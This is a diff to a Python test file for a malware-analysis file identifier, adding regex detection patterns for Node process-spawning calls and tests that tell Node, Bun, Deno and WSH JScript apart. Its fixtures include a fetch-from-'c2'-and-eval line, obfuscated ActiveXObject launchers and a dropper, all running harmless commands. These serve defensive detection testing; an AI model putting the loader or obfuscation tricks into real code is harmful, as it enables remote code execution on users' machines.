@@ -3,8 +3,10 @@
 # See the file 'docs/LICENSE.txt' for copying permission.
 
 import importlib
+import io
 import os
 import re
+import tarfile
 import tempfile
 
 import sflock.abstracts
@@ -111,10 +113,10 @@ def test_nodejs_literal_prefilter():
         rb"\b__dirname\b": b"__dirname",
         rb"\b__filename\b": b"__filename",
         rb"(?:require\s*\(|from\s+)['\"]child_process['\"]": b"require('child_process')",
-        rb"\bspawn\(": b"spawn(",
-        rb"\bexec\(": b"exec(",
-        rb"\bexecSync\(": b"execSync(",
-        rb"\bfork\(": b"fork(",
+        rb"(?<![.\w$])spawn\(": b"spawn(",
+        rb"(?<![.\w$])exec\(": b"exec(",
+        rb"(?<![.\w$])execSync\(": b"execSync(",
+        rb"(?<![.\w$])fork\(": b"fork(",
         rb"(?:require\s*\(|from\s+)['\"](fs|fs\/promises|path)['\"]": b"require('fs')",
         rb"\bfs\.readFile": b"fs.readFile",
         rb"\bfs\.writeFile": b"fs.writeFile",
@@ -183,3 +185,124 @@ def test_detect_shellcode_without_unicorn(monkeypatch):
     sample = File(contents=b"\x90" * 512)
     assert ident_mod.detect_shellcode(sample) is False
     assert identify(sample, check_shellcode=True) is False
+
+
+def test_runtime_patterns_have_no_control_bytes():
+    """A pattern written as "\b" in a non-raw string, or mangled on its way
+    into the file, holds a backspace byte and silently never matches."""
+    ident_mod = importlib.import_module("sflock.ident")
+    tables = (
+        ident_mod.nodejs_patterns,
+        ident_mod.browser_patterns,
+        ident_mod.wsh_patterns,
+        ident_mod.obfuscation_patterns,
+    )
+    for table in tables:
+        for pattern_list in table.values():
+            for _, pattern in pattern_list:
+                assert not re.search(rb"[\x00-\x08\x0b-\x1f]", pattern), pattern
+
+
+def test_runtime_scores():
+    ident_mod = importlib.import_module("sflock.ident")
+    wsh = File(contents=b"var sh = new ActiveXObject('WScript.Shell'); WScript.Echo(1);")
+    assert ident_mod.javascript_runtime_analyze(wsh)["scores"]["WSH"] >= 4
+    browser = File(contents=b"document.createElement('div'); window.addEventListener('load', f);")
+    assert ident_mod.javascript_runtime_analyze(browser)["scores"]["Browser"] >= 4
+
+
+NODE_JS = b"""const fs = require('fs');
+const { exec } = require('child_process');
+exec('whoami', (e, out) => fs.writeFileSync(process.env.TEMP + '/x', out));
+"""
+
+# obfuscator-style JScript: regex .exec( in a decoder loop, WSH object at the end.
+JSCRIPT_REGEX_EXEC = b"""function d(s){var r=/(.)(.)/g,m,o='';while((m=r.exec(s))!==null){o+=m[2]+m[1];}return o;}
+var a=r2.exec('x'),b=r3.exec('y');
+var sh=new ActiveXObject(d('cSrWpiStS.lhel'));sh.Run('calc');
+"""
+
+JSCRIPT_GETOBJECT = b"""function spawn(c) { return GetObject('winmgmts:').Get('Win32_Process').Create(c); }
+function exec(c) { return spawn(c); }
+spawn('calc'); exec('notepad');
+"""
+
+
+def test_identify_js_runtime():
+    assert identify(File(contents=NODE_JS, filename=b"a.js")) == "nodejs"
+    assert identify(File(contents=NODE_JS)) == "nodejs"
+    # Node via member calls on the child_process module.
+    member = b"const cp = require('child_process'); cp.exec('whoami'); cp.spawn('calc');"
+    assert identify(File(contents=member, filename=b"a.js")) == "nodejs"
+    # A Node dropper carrying a WSH payload as a string is still Node.
+    dropper = NODE_JS + b"fs.writeFileSync('a.js', \"new ActiveXObject('WScript.Shell').Run('calc')\");"
+    assert identify(File(contents=dropper, filename=b"a.js")) == "nodejs"
+    assert identify(File(contents=dropper)) == "nodejs"
+    # Only a JS runtime runs these, whatever the content.
+    esm = b"const r = await fetch('https://example.com/c2'); eval(await r.text());"
+    assert identify(File(contents=esm, filename=b"a.mjs")) == "nodejs"
+    assert identify(File(contents=esm, filename=b"a.cjs")) == "nodejs"
+
+
+# WSH objects hidden from the literal markers; one Node-looking API each.
+JSCRIPT_HIDDEN_EXEC = b"""var A = this['Active' + 'XObject']; var sh = new A('WSc' + 'ript.Shell');
+function exec(c) { return sh.Run(c, 0, true); }
+exec('calc'); exec('notepad');
+"""
+
+JSCRIPT_HIDDEN_UMD = b"""(function (global) {
+  global.run = function (c) { new global['Active' + 'XObject']('WSc' + 'ript.Shell').Run(c); };
+  global.run('calc');
+})(this);
+"""
+
+
+BUN_JS = b"""const p = Bun.spawn(['cmd', '/c', 'whoami']);
+await Bun.write('out.txt', await new Response(p.stdout).text());
+"""
+
+DENO_TS = b"""const cmd: Deno.Command = new Deno.Command('cmd', { args: ['/c', 'whoami'] });
+await Deno.writeTextFile('out.txt', new TextDecoder().decode((await cmd.output()).stdout));
+"""
+
+
+def test_identify_bun_deno():
+    assert identify(File(contents=BUN_JS, filename=b"a.js")) == "bun"
+    assert identify(File(contents=BUN_JS, filename=b"a.mjs")) == "bun"
+    assert identify(File(contents=BUN_JS)) == "bun"
+    assert identify(File(contents=b"import { $ } from 'bun'; await $`whoami`; Bun.exit(0);")) == "bun"
+    assert identify(File(contents=DENO_TS, filename=b"a.ts")) == "deno"
+    assert identify(File(contents=DENO_TS, filename=b"a.js")) == "deno"
+    assert identify(File(contents=b"import x from 'jsr:@std/fs'; Deno.exit(0);")) == "deno"
+    # A Node library that only feature-checks for the other runtimes.
+    detect = (
+        b"if (typeof Deno !== 'undefined') p = [Deno.build.os, Deno.build.arch, Deno.version.deno];\n"
+        b"if (typeof Bun !== 'undefined') p = [Bun.version];\n"
+    )
+    assert identify(File(contents=detect + NODE_JS, filename=b"a.js")) == "nodejs"
+    assert identify(File(contents=detect + NODE_JS)) == "nodejs"
+
+
+def test_identify_jscript_not_nodejs():
+    for sample in (JSCRIPT_REGEX_EXEC, JSCRIPT_GETOBJECT, JSCRIPT_HIDDEN_EXEC, JSCRIPT_HIDDEN_UMD):
+        assert identify(File(contents=sample, filename=b"a.js")) == "js"
+        assert identify(File(contents=sample)) == "js"
+    # Encoded JScript is wscript-only, whatever the decoded text looks like.
+    assert identify(File(contents=NODE_JS, filename=b"a.jse")) == "js"
+
+
+def test_identify_text_and_binary_not_js():
+    prose = (
+        b"Open the window and look at the screen. Your browser history and every cookie\n"
+        b"are stored in the document folder. The navigator will fetch the location later.\n"
+    )
+    assert identify(File(contents=prose)) != "js"
+    assert identify(File(b"tests/files/readelf.cab")) == "cab"
+
+    # An uncompressed tar of a Node script is a tar, not a script.
+    buf = io.BytesIO()
+    with tarfile.open(fileobj=buf, mode="w") as tar:
+        info = tarfile.TarInfo("a.js")
+        info.size = len(NODE_JS)
+        tar.addfile(info, io.BytesIO(NODE_JS))
+    assert identify(File(contents=buf.getvalue())) == "tar"
